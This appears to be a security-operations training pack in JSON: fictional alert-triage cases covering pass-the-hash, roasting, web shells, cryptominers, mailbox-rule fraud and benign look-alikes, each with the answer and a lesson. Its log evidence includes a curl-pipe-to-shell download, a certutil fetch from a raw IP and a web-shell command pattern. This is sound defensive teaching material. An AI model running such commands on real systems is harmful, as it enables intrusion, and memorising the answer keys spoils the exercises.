@@ -1,0 +1,794 @@
+{
+ "pack": "soc",
+ "cases": [
+  {
+   "dx": "pass_the_hash",
+   "from": "Identity threat detection",
+   "subj": "adm-jsmith authenticating to servers while its owner is on a flight",
+   "body": "Alert: privileged account logon to more than 10 hosts in 15 minutes. Account CORP\\adm-jsmith. Source WS-1830 (10.30.9.30).",
+   "c": {
+    "ad": {
+     "table": {
+      "columns": [
+       "Time",
+       "Target",
+       "Event",
+       "Logon Type",
+       "Auth Package",
+       "Source Workstation",
+       "Source IP"
+      ],
+      "rows": [
+       [
+        "14:05:11",
+        "SRV-APP01",
+        "4624",
+        "3",
+        "NTLM V2",
+        "WS-1830",
+        "10.30.9.30"
+       ],
+       [
+        "14:05:40",
+        "SRV-SQL01",
+        "4624",
+        "3",
+        "NTLM V2",
+        "WS-1830",
+        "10.30.9.30"
+       ],
+       [
+        "14:06:02",
+        "SRV-FILE02",
+        "4624",
+        "3",
+        "NTLM V2",
+        "WS-1830",
+        "10.30.9.30"
+       ],
+       [
+        "...",
+        "(9 more servers)",
+        "4624",
+        "3",
+        "NTLM V2",
+        "WS-1830",
+        "10.30.9.30"
+       ]
+      ]
+     },
+     "note": "No 4768 TGT request for adm-jsmith on any DC today. This account normally authenticates with Kerberos."
+    },
+    "edr": "WS-1830 (user r.ito logged on): 14:02 event 4624 Logon Type 9, Logon Process 'seclogo', network credentials adm-jsmith, created by C:\\ProgramData\\t\\x.exe (unsigned, run by r.ito).",
+    "context": "John Smith (IT admin): HR travel shows a flight Amsterdam to Toronto, 12:40-21:00 today. adm-jsmith RDP'd to WS-1830 last Tuesday to fix a printer driver and the session was disconnected, not logged off.",
+    "change": "No admin work scheduled.",
+    "related": "WS-1830: 'Credential access tool' (Medium) yesterday, auto-remediated, not investigated."
+   },
+   "key": [
+    "ad",
+    "edr"
+   ],
+   "why": "The admin's NTLM hash was left in memory on WS-1830 by a disconnected session. A tool on that PC started a type 9 'seclogo' logon with the stolen hash and used it for NTLM network logons to a dozen servers, with no Kerberos ticket ever requested, while the real admin was in the air.",
+   "lesson": "NTLM network logons for an account that normally uses Kerberos, no TGT request, and a type 9 'seclogo' logon on the source = pass-the-hash. Don't log on to user workstations with domain admin accounts; use admin tiering and LAPS.",
+   "topics": [
+    "T1550.002 Pass the Hash",
+    "Active Directory"
+   ],
+   "near": {
+    "rdp_lateral": "These are network logons (type 3) with NTLM, not RDP sessions (type 10)."
+   }
+  },
+  {
+   "dx": "asrep_roasting",
+   "from": "SIEM rule",
+   "subj": "Kerberos logons without pre-authentication from a contractor laptop",
+   "body": "Kerberos AS requests with pre-authentication type 0. Source 10.30.14.7 (LT-C-087). Accounts: m.ortiz, svc-legacyapp, test.scan.",
+   "c": {
+    "ad": {
+     "table": {
+      "columns": [
+       "Time",
+       "Event",
+       "Account",
+       "Pre-Authentication Type",
+       "Ticket Encryption Type",
+       "Client Address",
+       "Result Code"
+      ],
+      "rows": [
+       [
+        "13:00:02",
+        "4768",
+        "m.ortiz",
+        "0",
+        "0x17",
+        "::ffff:10.30.14.7",
+        "0x0"
+       ],
+       [
+        "13:00:02",
+        "4768",
+        "svc-legacyapp",
+        "0",
+        "0x17",
+        "::ffff:10.30.14.7",
+        "0x0"
+       ],
+       [
+        "13:00:03",
+        "4768",
+        "test.scan",
+        "0",
+        "0x17",
+        "::ffff:10.30.14.7",
+        "0x0"
+       ]
+      ]
+     }
+    },
+    "edr": "LT-C-087 12:58: C:\\Users\\Public\\r.exe ran an LDAP search with filter (userAccountControl:1.2.840.113556.1.4.803:=4194304), then sent 3 Kerberos AS-REQs. r.exe: unsigned, prevalence 1.",
+    "context": "The 3 accounts have 'Do not require Kerberos preauthentication' set (legacy app compatibility, 2017). LT-C-087: contractor laptop, Facilities project, joined last month.",
+    "ask": "Contractor: \"I only use the room booking app and email.\"",
+    "change": "No security test or audit approved for this laptop."
+   },
+   "key": [
+    "ad",
+    "edr"
+   ],
+   "why": "A tool on the contractor laptop searched LDAP for accounts with the DONT_REQ_PREAUTH flag (4194304) and requested a TGT for each without pre-authentication. The replies contain RC4-encrypted material that can be cracked offline.",
+   "lesson": "4768 with Pre-Authentication Type 0 for accounts flagged DONT_REQ_PREAUTH = AS-REP roasting. Turn pre-authentication back on for those accounts and reset their passwords.",
+   "topics": [
+    "T1558.004 AS-REP Roasting",
+    "Active Directory"
+   ],
+   "near": {
+    "kerberoasting": "Kerberoasting requests service tickets (4769) for SPN accounts. These are TGT requests (4768) without pre-authentication."
+   }
+  },
+  {
+   "dx": "authorized_pentest",
+   "from": "Identity threat detection",
+   "subj": "Mass LDAP enumeration from LT-SEC-12",
+   "body": "LT-SEC-12 (10.30.15.12) pulled all users, groups, computers, GPOs and ACLs from DC02 in 4 minutes as CORP\\rt-ops2, and enumerated sessions on 1,100 hosts.",
+   "c": {
+    "ad": "LDAP: 48,000 objects returned to 10.30.15.12, including nTSecurityDescriptor for every object. NetSessionEnum against 1,100 hosts. Pattern matches a well-known AD attack-path collector.",
+    "context": "rt-ops2: Internal Red Team (Security department). LT-SEC-12: red team laptop, tagged 'Offensive tooling permitted'.",
+    "change": "RT-2026-09: internal red team exercise, objective 'path to Domain Admin from a standard user', 2026-12-07 to 2026-12-18. Rules of engagement on file. SOC deliberately NOT pre-briefed (detection test). White cell contact: Head of Security.",
+    "ask": "Head of Security (white cell, called on known number): \"Yes, that's ours. Log your detection time and keep working it as if it were real until I say otherwise.\"",
+    "related": "None yet."
+   },
+   "key": [
+    "change",
+    "ask"
+   ],
+   "why": "The enumeration is real AD reconnaissance, but it comes from the internal red team's laptop under a signed-off exercise. The white cell, not the team itself, confirms it.",
+   "lesson": "Unannounced red team exercises test the SOC. Verify through the white cell (not the suspicious account or a chat claim), record your detection time and keep running the playbook. Authorization lives in the rules of engagement.",
+   "topics": [
+    "T1087.002 Domain Account Discovery",
+    "Red team"
+   ],
+   "near": {
+    "ad_recon": "The behaviour is AD reconnaissance, yes. Who is behind it, and is it authorized?"
+   }
+  },
+  {
+   "dx": "priv_group_add",
+   "from": "SIEM alert",
+   "subj": "Domain Admins changed outside the change window",
+   "body": "DC01 at 23:47: CORP\\hd-svc-reset put CORP\\t.nguyen into the group. Taken out again at 00:09.",
+   "c": {
+    "ad": {
+     "table": {
+      "columns": [
+       "Time",
+       "Host",
+       "Event",
+       "Subject",
+       "Detail"
+      ],
+      "rows": [
+       [
+        "23:47:12",
+        "DC01",
+        "4728 Member added to security-enabled global group",
+        "hd-svc-reset",
+        "Member t.nguyen, group Domain Admins"
+       ],
+       [
+        "23:52:40",
+        "DC02",
+        "4624 Logon Type 10",
+        "t.nguyen",
+        "from 10.30.7.15"
+       ],
+       [
+        "23:55:03",
+        "DC02",
+        "4698 Scheduled task created",
+        "t.nguyen",
+        "\\Microsoft\\Windows\\Maint\\Upd, runs as SYSTEM"
+       ],
+       [
+        "00:09:30",
+        "DC01",
+        "4729 Member removed from security-enabled global group",
+        "hd-svc-reset",
+        "Member t.nguyen, group Domain Admins"
+       ]
+      ]
+     }
+    },
+    "context": "hd-svc-reset: account of the self-service password reset tool. Delegated 'Reset password' on user OUs, but someone also gave it full control of the Domain Admins group in 2022. t.nguyen: marketing coordinator.",
+    "change": "No change ticket for Domain Admins membership. Change freeze in effect.",
+    "ask": "t.nguyen: \"Domain what? I was at home watching TV.\"",
+    "edr": "Password reset web server: new web request pattern at 23:46 from 10.30.7.15 to an admin-only API endpoint."
+   },
+   "key": [
+    "ad",
+    "context"
+   ],
+   "why": "An over-privileged service account was used to put a marketing user into Domain Admins for 22 minutes, long enough to log on to a DC and plant a scheduled task, then the membership was removed to hide it.",
+   "lesson": "Any change to Domain Admins should page someone. Add-then-remove within minutes is a way to grab access briefly; check what was done while privileged and audit who can write to privileged groups.",
+   "topics": [
+    "T1098 Account Manipulation",
+    "Active Directory"
+   ],
+   "near": {
+    "rogue_local_admin": "No new account was created; an existing one was given privilege."
+   }
+  },
+  {
+   "dx": "scheduled_task_benign",
+   "from": "EDR alert",
+   "subj": "New SYSTEM scheduled task appears on 240 workstations",
+   "body": "Scheduled task created (4698) that runs from a non-standard path as SYSTEM. Task \\CorpIT\\CleanTemp, action C:\\ProgramData\\CorpIT\\cleantemp.cmd. 240 hosts in 20 minutes.",
+   "c": {
+    "edr": "Task created by svchost.exe (Group Policy client) right after a policy refresh. cleantemp.cmd (3 lines): deletes *.tmp from %SystemRoot%\\Temp and files older than 14 days from user Temp folders with forfiles.",
+    "ad": "DC01 08:58: 5136 gPLink changed on OU=Workstations, linking GPO 'WS - Temp cleanup'. Changed by adm-lpark.",
+    "change": "CHG-8855: Link GPO 'WS - Temp cleanup' to OU Workstations, 2026-12-08 09:00. CAB approved. Implementer: adm-lpark.",
+    "hash": "cleantemp.cmd: plain batch file delivered from \\\\corp.example\\SYSVOL\\corp.example\\Policies\\{...}.",
+    "related": "None."
+   },
+   "key": [
+    "change",
+    "ad"
+   ],
+   "why": "The task arrived through a GPO linked by the named implementer of an approved change, and the script only deletes temp files.",
+   "lesson": "Identical persistence on hundreds of hosts at once points to a central mechanism. Confirm it: GPO link event, implementer, change record, and read the script. Alert on GPO links without a change too, because attackers deploy that way.",
+   "topics": [
+    "T1053.005 Scheduled Task",
+    "Group Policy"
+   ],
+   "near": {
+    "persistence_run_key": "Malicious persistence doesn't arrive via a CAB-approved GPO running a three-line cleanup script."
+   }
+  },
+  {
+   "dx": "cryptominer",
+   "from": "Ops on-call",
+   "subj": "web04 slow, load average 32 on an 8-core box",
+   "body": "Monitoring shows web04 load average above 30 for 40 hours. Page response times tripled. No increase in visitor traffic.",
+   "c": {
+    "proc": "ps -eo user,pid,ppid,%cpu,cmd --sort=-%cpu | head -3\nUSER       PID  PPID %CPU CMD\nwww-data 28131     1  781 /tmp/.x/sysupd --donate-level 1 -o pool.coinpool.example:3333\nwww-data  1422  1401  2.1 php-fpm: pool www",
+    "proxy": "Firewall: web04 -> 198.51.100.140:3333 TCP, one connection established for 40 h. Cleartext sample shows JSON-RPC 'mining.submit'.",
+    "edr": "Sunday 03:12: php-fpm (www-data) ran: sh -c 'curl -s http://198.51.100.140/i.sh | sh'. The site runs an outdated file-upload plugin with a known remote code execution flaw.",
+    "dns": "pool.coinpool.example resolved by web04 every 10 minutes since Sunday.",
+    "change": "No deployments to web04 since November."
+   },
+   "key": [
+    "proc",
+    "proxy"
+   ],
+   "why": "An exploited PHP plugin let the attacker download and start a miner as www-data. It uses almost all 8 cores and keeps a permanent connection to a mining pool on port 3333.",
+   "lesson": "Sustained CPU with no traffic increase, a process in /tmp and a long-lived connection to a pool port speaking 'mining.submit' = cryptominer. Kill it, but also patch the entry point or it will be back tomorrow.",
+   "topics": [
+    "T1496 Resource Hijacking",
+    "Linux"
+   ],
+   "near": {
+    "webshell": "The vulnerable PHP plugin was the way in. What is actually eating the CPU?"
+   }
+  },
+  {
+   "dx": "webshell",
+   "from": "EDR alert",
+   "subj": "Customer portal process ran whoami and net user on EXT01",
+   "body": "Suspicious discovery commands started by a server application. Host EXT01 (DMZ, 172.16.20.11). Parent is the portal's application pool process.",
+   "c": {
+    "proc": "w3wp.exe -ap \"CustomerPortal\"\n ├─ cmd.exe /c whoami\n ├─ cmd.exe /c net user\n └─ cmd.exe /c type C:\\inetpub\\wwwroot\\portal\\web.config",
+    "edr": {
+     "table": {
+      "columns": [
+       "Time",
+       "Event",
+       "Detail"
+      ],
+      "rows": [
+       [
+        "02:39:58",
+        "FileCreate",
+        "C:\\inetpub\\wwwroot\\portal\\uploads\\img_2291.aspx (written by w3wp.exe)"
+       ],
+       [
+        "02:42:10",
+        "Process",
+        "w3wp.exe -> cmd.exe /c whoami"
+       ],
+       [
+        "02:42:31",
+        "Process",
+        "w3wp.exe -> cmd.exe /c net user"
+       ],
+       [
+        "02:43:05",
+        "Process",
+        "w3wp.exe -> cmd.exe /c type ...\\web.config"
+       ]
+      ]
+     }
+    },
+    "proxy": {
+     "table": {
+      "columns": [
+       "Time",
+       "Client IP",
+       "Method",
+       "URI",
+       "Status",
+       "User-Agent"
+      ],
+      "rows": [
+       [
+        "02:39:57",
+        "203.0.113.88",
+        "POST",
+        "/api/avatar/upload",
+        "200",
+        "python-requests/2.31"
+       ],
+       [
+        "02:42:09",
+        "203.0.113.88",
+        "POST",
+        "/uploads/img_2291.aspx",
+        "200",
+        "python-requests/2.31"
+       ],
+       [
+        "02:42:30",
+        "203.0.113.88",
+        "POST",
+        "/uploads/img_2291.aspx",
+        "200",
+        "python-requests/2.31"
+       ]
+      ]
+     },
+     "note": "IIS log, EXT01."
+    },
+    "hash": "img_2291.aspx: 1.1 KB, passes Request.Form[\"c\"] to Process.Start(\"cmd.exe\", \"/c \" + ...). Not part of any application release.",
+    "change": "No deployments to EXT01 since 11-20."
+   },
+   "key": [
+    "edr",
+    "proxy"
+   ],
+   "why": "An attacker uploaded an .aspx file through the avatar upload API, then sent commands to it. IIS runs it inside the app pool, so w3wp.exe spawns cmd.exe for every command.",
+   "lesson": "A web server worker process should never spawn cmd.exe. Look for a new script in a writable web folder and POSTs to it in the web log. Remove it, fix upload validation, and rotate any secrets in web.config.",
+   "topics": [
+    "T1505.003 Web Shell",
+    "IIS"
+   ],
+   "near": {
+    "ad_recon": "whoami and net user are what they ran. How are they running commands on a DMZ server at all?"
+   }
+  },
+  {
+   "dx": "certutil_download",
+   "from": "EDR alert",
+   "subj": "Certificate utility fetched a file from a raw IP on KIOSK-07",
+   "body": "Windows certificate tool used to retrieve a remote file. Host KIOSK-07 (lobby visitor kiosk), user kioskuser. Severity: High.",
+   "c": {
+    "proc": "msedge.exe --kiosk (visitor portal)\n └─ cmd.exe (opened from the browser's 'Save as' dialog)\n     └─ certutil.exe -urlcache -split -f http://198.51.100.23/k.txt C:\\Users\\kioskuser\\AppData\\Local\\Temp\\k.exe",
+    "proxy": "14:16:40 GET http://198.51.100.23/k.txt 200, 319,488 bytes, user-agent 'CertUtil URL Agent'. Category: Uncategorized.",
+    "edr": "k.exe written to Temp, execution blocked by application control (unsigned file in a user-writable path).",
+    "hash": "k.exe: a Windows executable despite the .txt name on the server. Unsigned, prevalence 1, SHA256 0bad...0bad (lab placeholder).",
+    "context": "KIOSK-07 sits in the visitor lobby. CCTV shows a visitor at it 14:10-14:22."
+   },
+   "key": [
+    "proc",
+    "proxy"
+   ],
+   "why": "A visitor escaped the kiosk browser through a file dialog and used certutil, a signed Windows binary, to download an executable from a raw IP. Application control stopped it from running.",
+   "lesson": "certutil -urlcache -f (like bitsadmin or curl) is a built-in downloader: a signed binary bringing in a file from a raw IP = ingress tool transfer. On kiosks, lock down shell escapes such as file dialogs and use application control.",
+   "topics": [
+    "T1105 Ingress Tool Transfer",
+    "Living off the land"
+   ],
+   "near": {
+    "lolbin_proxy": "certutil isn't executing anything here, it's downloading. What is the technique for bringing tools in?"
+   }
+  },
+  {
+   "dx": "mailbox_rule_abuse",
+   "from": "Cloud app security alert",
+   "subj": "Suspicious mailbox configuration change for k.wright",
+   "body": "Alert: a newly created setting moves mail into an obscure folder. User k.wright@corp.example (Credit Control). Made from 198.51.100.93.",
+   "c": {
+    "cloudaudit": {
+     "table": {
+      "columns": [
+       "Time",
+       "Operation",
+       "Parameters",
+       "Client IP"
+      ],
+      "rows": [
+       [
+        "09:14",
+        "New-InboxRule",
+        "Name '.'; SubjectOrBodyContainsWords: invoice, payment, remittance, bank; MoveToFolder: RSS Feeds; MarkAsRead: True",
+        "198.51.100.93"
+       ],
+       [
+        "09:15",
+        "New-InboxRule",
+        "Name '..'; SubjectOrBodyContainsWords: invoice, remittance; ForwardTo: ar.remit@mail.example",
+        "198.51.100.93"
+       ]
+      ]
+     }
+    },
+    "email": "Since 09:15: 14 messages auto-forwarded to ar.remit@mail.example, all containing 'invoice' or 'remittance'. None visible in the user's Inbox.",
+    "ask": "\"I haven't touched my rules. Funny, I haven't seen a single customer remittance today.\"",
+    "related": "INC-4410 (Monday): k.wright typed her password into a phishing page. Password was reset; sessions were not revoked.",
+    "signin": "198.51.100.93: Outlook on the web from an unmanaged browser at 09:10, using an existing session."
+   },
+   "key": [
+    "cloudaudit",
+    "email"
+   ],
+   "why": "Using a session that survived Monday's password reset, the attacker created two rules: one hides finance emails in RSS Feeds and marks them read, the other forwards them outside. This is preparation for payment fraud.",
+   "lesson": "Rules that move finance keywords to RSS Feeds or Archive, mark them read, or forward them externally are classic post-compromise BEC prep. Remove the rules, revoke sessions (a reset alone isn't enough) and block external auto-forwarding by default.",
+   "topics": [
+    "T1564.008 Email Hiding Rules",
+    "T1114.003 Email Forwarding Rule"
+   ],
+   "near": {
+    "phish_cred_harvest": "That's how the account was lost on Monday. The alert is about what the attacker set up today."
+   }
+  },
+  {
+   "dx": "exposed_access_key",
+   "from": "Cloud security alert",
+   "subj": "Calls from an unfamiliar network using the CI deploy key",
+   "body": "Cloud user ci-deployer made GetCallerIdentity, ListBuckets and DescribeInstances calls from 203.0.113.201. All earlier activity for this user came from the CI runners' NAT (192.0.2.130).",
+   "c": {
+    "cloudaudit": {
+     "table": {
+      "columns": [
+       "Time (UTC)",
+       "eventName",
+       "sourceIPAddress",
+       "userAgent",
+       "errorCode"
+      ],
+      "rows": [
+       [
+        "03:14:02",
+        "GetCallerIdentity",
+        "203.0.113.201",
+        "Boto3/1.34",
+        "-"
+       ],
+       [
+        "03:14:09",
+        "ListBuckets",
+        "203.0.113.201",
+        "Boto3/1.34",
+        "-"
+       ],
+       [
+        "03:15:30",
+        "DescribeInstances",
+        "203.0.113.201",
+        "Boto3/1.34",
+        "-"
+       ],
+       [
+        "03:16:11",
+        "CreateUser",
+        "203.0.113.201",
+        "Boto3/1.34",
+        "AccessDenied"
+       ],
+       [
+        "03:17:40",
+        "RunInstances",
+        "203.0.113.201",
+        "Boto3/1.34",
+        "Client.UnauthorizedOperation"
+       ]
+      ]
+     }
+    },
+    "ti": "Code host secret-scanning alert: an access key for ci-deployer (AKIA...EXAMPLE, redacted) was committed to a public repository at 2026-12-07 22:51, in a developer's personal fork.",
+    "context": "ci-deployer: long-lived access key, created 2024, never rotated. Policy: S3 read and ec2:Describe*.",
+    "ask": "Developer: \"I forked the repo to my own account to test something, and the .env file was in it. Oh no.\"",
+    "change": "No CI pipeline changes or new runners."
+   },
+   "key": [
+    "cloudaudit",
+    "ti"
+   ],
+   "why": "A long-lived CI key leaked to a public fork and was picked up within hours. The first call, GetCallerIdentity, is the attacker checking whose key it is; then they enumerate and try to escalate, which the narrow policy blocked.",
+   "lesson": "A new IP whose first call is GetCallerIdentity = someone testing a stolen key. Deactivate and rotate the key immediately, review everything it did, and move CI to short-lived role credentials (OIDC) instead of static keys.",
+   "topics": [
+    "T1552.001 Credentials in Files",
+    "AWS"
+   ],
+   "near": {
+    "impossible_travel_real": "No person signed in here. Which credential is being used, and how did it get out?"
+   }
+  },
+  {
+   "dx": "insider_usb",
+   "from": "Endpoint DLP alert",
+   "subj": "4,100 files copied to an external disk by a Sales user",
+   "body": "User d.hartmann copied 4,100 files (2.3 GB) from \\\\FILES01\\Sales$ to E:\\ (new storage device, first seen today) between 17:40 and 18:05.",
+   "c": {
+    "edr": {
+     "table": {
+      "columns": [
+       "Time",
+       "Event",
+       "Detail"
+      ],
+      "rows": [
+       [
+        "17:40",
+        "Device connected",
+        "Removable disk, vendor 'Generic', serial 4C53-xxxx, first seen anywhere in the fleet"
+       ],
+       [
+        "17:41-18:05",
+        "FileCopy x4,100",
+        "\\\\FILES01\\Sales$ -> E:\\Sales\\"
+       ],
+       [
+        "17:52",
+        "FileCopy",
+        "Customer_Pricing_2027.xlsx"
+       ],
+       [
+        "17:58",
+        "FileCopy",
+        "Contacts_export.csv (18,000 rows)"
+       ]
+      ]
+     }
+    },
+    "context": "HR: d.hartmann resigned 12-01, last day 12-19. Exit interview note: joining a competitor.",
+    "ask": "Manager: \"He's handing over his accounts. He has no reason to take customer pricing home.\"",
+    "email": "No large or external emails from d.hartmann.",
+    "proxy": "No uploads to cloud storage or webmail."
+   },
+   "key": [
+    "edr",
+    "context"
+   ],
+   "why": "A departing salesperson copied customer pricing and contact lists to a brand-new removable drive after hours, with no business reason according to his manager.",
+   "lesson": "Departing employee + bulk copy of commercially sensitive files to new removable media = insider data theft. Involve HR and Legal early, preserve evidence, and block unapproved removable storage so the next one is a block, not an alert.",
+   "topics": [
+    "T1052.001 Exfiltration over USB",
+    "Insider risk"
+   ],
+   "near": {
+    "personal_email_exfil": "Check the channel: nothing went out by email."
+   }
+  },
+  {
+   "dx": "remote_access_tool",
+   "from": "Bianca, Accounts",
+   "subj": "Someone from 'IT' phoned and was moving my mouse",
+   "body": "A man said he was from the IT department and needed to fix an email problem. He had me go to a website and run a small program, then he was clicking around on my PC. He hung up when I asked for his name.",
+   "c": {
+    "proc": "msedge.exe\n └─ C:\\Users\\b.russo\\Downloads\\QuickHelp_Setup.exe\n     └─ C:\\Program Files\\QuickHelp\\QuickHelp.exe (service QuickHelpSvc)",
+    "hash": "QuickHelp_Setup.exe: genuine, signed commercial remote-support tool ('QuickHelp Software AB'). Not in the approved software catalogue. Prevalence 1.",
+    "proxy": "14:02 GET hxxps://quickhelp.example/download. 14:04-14:31 persistent TLS to relay.quickhelp.example (198.51.100.212): 41 MB in, 12 MB out.",
+    "edr": "14:20 Explorer browsing \\\\FILES01\\Finance$. 14:25 browser opened the saved passwords page. 14:31 QuickHelp session ended.",
+    "context": "The approved support tool is CorpAssist, always started by the service desk from a ticket. No ticket for b.russo today."
+   },
+   "key": [
+    "proxy",
+    "context"
+   ],
+   "why": "A fake IT caller talked the user into installing a legitimate remote-support tool and then controlled her PC through the vendor's relay, browsing finance shares and saved passwords. The tool is genuine; its use is not.",
+   "lesson": "Signed, legitimate remote-access tools are a favourite attacker channel: the signature is fine, the context isn't. Allow only the approved RMM, and teach staff that IT never cold-calls asking them to install software.",
+   "topics": [
+    "T1219 Remote Access Software",
+    "Social engineering"
+   ],
+   "near": {
+    "helpdesk_social_eng": "Help-desk social engineering targets your service desk to reset someone's account. Here the caller went straight to the user to get control of her PC."
+   }
+  },
+  {
+   "dx": "spam_graymail",
+   "from": "Phish report button",
+   "subj": "User-reported: 'Last chance: 40% off conference passes'",
+   "body": "p.chen (Engineering) asks: 'Is this phishing? I never signed up for this.' The same message reached 3,200 recipients across the company.",
+   "c": {
+    "email": {
+     "table": {
+      "columns": [
+       "Field",
+       "Value"
+      ],
+      "rows": [
+       [
+        "From",
+        "Events Team <offers@techsummit-events.example>"
+       ],
+       [
+        "Return-Path",
+        "bounce@mailer.esp.example"
+       ],
+       [
+        "SPF / DKIM / DMARC",
+        "pass / pass / pass (aligned with techsummit-events.example)"
+       ],
+       [
+        "List-Unsubscribe",
+        "present"
+       ],
+       [
+        "Links / attachments",
+        "techsummit-events.example/tickets via click-tracking redirect / none"
+       ]
+      ]
+     }
+    },
+    "ti": "techsummit-events.example: domain age 6 years, category Business/Events, no malicious reports. Sender is a mainstream bulk-mail provider.",
+    "proxy": "17 users clicked; all landed on a ticket sales page. No login forms, no downloads.",
+    "related": "Same sender reported 3 times last year, all classified as marketing.",
+    "context": "Engineering attended this conference in 2025; the attendee list is the likely source."
+   },
+   "key": [
+    "email",
+    "ti"
+   ],
+   "why": "Fully aligned authentication from an established events company, an unsubscribe header, and a link to a plain ticket page with no credential capture or payload. Unwanted marketing, not an attack.",
+   "lesson": "Not every reported email is phishing. Aligned SPF/DKIM/DMARC on an established domain, an unsubscribe header and no credential capture or payload = graymail. Handle it with bulk-mail filtering and thank the reporter anyway.",
+   "topics": [
+    "Email security",
+    "Triage"
+   ],
+   "near": {
+    "phish_cred_harvest": "Follow the link: no login form, aligned authentication, a 6-year-old domain. Annoying, not malicious."
+   }
+  },
+  {
+   "dx": "backup_job",
+   "from": "NDR alert",
+   "subj": "New nightly SFTP stream of 22 GB from DB-ERP01",
+   "body": "Model flagged a new destination: DB-ERP01 (10.10.7.5) to 192.0.2.220 port 22, about 22 GB per night for the last 3 nights, 02:10-02:50. Never seen before Thursday.",
+   "c": {
+    "proxy": {
+     "table": {
+      "columns": [
+       "Date",
+       "Src",
+       "Dest",
+       "Port",
+       "Bytes out",
+       "Duration"
+      ],
+      "rows": [
+       [
+        "Thu",
+        "10.10.7.5",
+        "192.0.2.220",
+        "22",
+        "21.7 GB",
+        "02:10-02:48"
+       ],
+       [
+        "Fri",
+        "10.10.7.5",
+        "192.0.2.220",
+        "22",
+        "21.9 GB",
+        "02:10-02:49"
+       ],
+       [
+        "Sat",
+        "10.10.7.5",
+        "192.0.2.220",
+        "22",
+        "22.0 GB",
+        "02:10-02:50"
+       ]
+      ]
+     }
+    },
+    "edr": "cron as user dbship: /opt/dbship/ship.sh -> sftp -b /opt/dbship/batch dbship@192.0.2.220, uploading erp_full_<date>.dump.gpg (encrypted with the company DR key).",
+    "change": "CHG-8829: Off-site copy of ERP database dumps to the new DR site (colocation), implemented Thursday.",
+    "context": "192.0.2.220: CMDB 'DR-SITE-SFTP01', company-owned server in the colocation facility.",
+    "ask": "DBA: \"Yep, that's the new DR shipping job. It went live Thursday.\""
+   },
+   "key": [
+    "change",
+    "context"
+   ],
+   "why": "The new flow is the DR job shipping encrypted ERP dumps to the company's own server in its colocation site, under a change implemented the night the flow first appeared.",
+   "lesson": "When a large new outbound flow appears, start with who owns the destination. Your own DR site, an encrypted dump and a matching change = replication. Add the flow to the baseline with an owner, so a change of destination still alerts.",
+   "topics": [
+    "Network detection",
+    "Tuning"
+   ],
+   "near": {
+    "exfil_alt_protocol": "The protocol and the size fit exfiltration. Who owns the destination?"
+   }
+  },
+  {
+   "dx": "vpn_travel",
+   "from": "Identity protection alert",
+   "subj": "Sign-in from Frankfurt for a London-based user",
+   "body": "User o.adebayo@corp.example: 14 successful sign-ins since 08:00 from 198.51.100.48, located in Frankfurt, DE. User has never signed in from Germany before. Risk: medium.",
+   "c": {
+    "signin": {
+     "table": {
+      "columns": [
+       "Time (UTC)",
+       "IP",
+       "Location",
+       "Device",
+       "Compliant",
+       "MFA",
+       "App"
+      ],
+      "rows": [
+       [
+        "08:01",
+        "198.51.100.48",
+        "Frankfurt, DE",
+        "LT-3318 (Windows)",
+        "Yes",
+        "Windows Hello",
+        "Outlook"
+       ],
+       [
+        "08:15",
+        "198.51.100.48",
+        "Frankfurt, DE",
+        "LT-3318 (Windows)",
+        "Yes",
+        "Previously satisfied",
+        "Teams"
+       ]
+      ]
+     },
+     "note": "198.51.100.48 is a published egress IP of the company's cloud web gateway, Frankfurt PoP."
+    },
+    "proxy": "Cloud gateway: LT-3318 connected to PoP FRA-2 since 07:58 because the LON-1 PoP is in maintenance.",
+    "change": "Vendor notice: London PoP maintenance 2026-12-09 06:00-12:00, traffic rerouted to Frankfurt.",
+    "related": "47 other London users raised the same alert this morning.",
+    "ask": "\"I'm at my desk in London, same as always.\""
+   },
+   "key": [
+    "signin",
+    "related"
+   ],
+   "why": "The gateway's London PoP is in maintenance, so everyone's traffic now leaves through Frankfurt. Same compliant laptop, normal MFA, and 47 colleagues 'in Frankfurt' at the same moment.",
+   "lesson": "Geolocation follows the egress IP, not the person. Keep your VPN and cloud gateway egress ranges in named locations, so a PoP failover doesn't become a wave of 'unusual country' alerts.",
+   "topics": [
+    "Impossible travel",
+    "Secure web gateway"
+   ],
+   "near": {
+    "impossible_travel_real": "Same compliant laptop, MFA as usual, and 47 colleagues suddenly 'in Frankfurt' too."
+   }
+  }
+ ]
+}
